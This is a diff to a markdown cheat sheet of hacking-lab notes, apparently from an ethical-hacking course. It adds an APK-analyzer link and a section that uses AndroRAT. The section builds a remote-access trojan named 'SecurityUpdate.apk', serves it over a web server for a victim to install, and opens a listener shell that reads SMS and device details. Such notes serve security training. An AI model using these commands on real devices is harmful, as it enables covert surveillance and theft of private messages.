@@ -63,6 +63,12 @@
 | https://www.phishtank.com/ | PhishTank is a free community site on which anyone can submit, verify, track, and share phishing data. |
 | https://ciso.eccouncil.org/phishing-solutions/ | OhPhish is a phishing simulation tool that provides an organization with a platform to launch phishing simulation campaigns on its employees. |
 
+## Hacking Mobile Platforms
+
+| URL | Note |
+|--|--|
+| https://www.sisik.eu/apk-tool | Sixo Online APK Analyzer allows you to analyze various details about Android APK files. It can decompile binary XML files and resources. |
+
 # Using iLab
 
 ## Parrot Security VM
@@ -682,6 +688,25 @@ cd /home/attacker/social-engineer-toolkit
 cd /home/attacker/PhoneSploit
 python3 -m pip install colorama
 python3 phonesploit.py
+```
+
+## Hack an Android Device by Creating APK File using AndroRAT
+
+```bash
+cd /home/attacker/AndroRAT
+python3 androRAT.py --build -i 10.10.1.13 -p 4444 -o SecurityUpdate.apk
+
+# Share the APK by httpd, and install on Android by visiting http://10.10.1.13/share/
+cp /home/attacker/AndroRAT/SecurityUpdate.apk /var/www/html/share/
+
+python3 androRAT.py --shell -i 0.0.0.0 -p 4444
+
+# After the APK is installed, we can run the following commands in androRAT shell.
+help
+deviceInfo
+getSMS inbox
+getMACAddress
+exit
 ```
 
 # Tools with a lot of features and deserved a standalone page
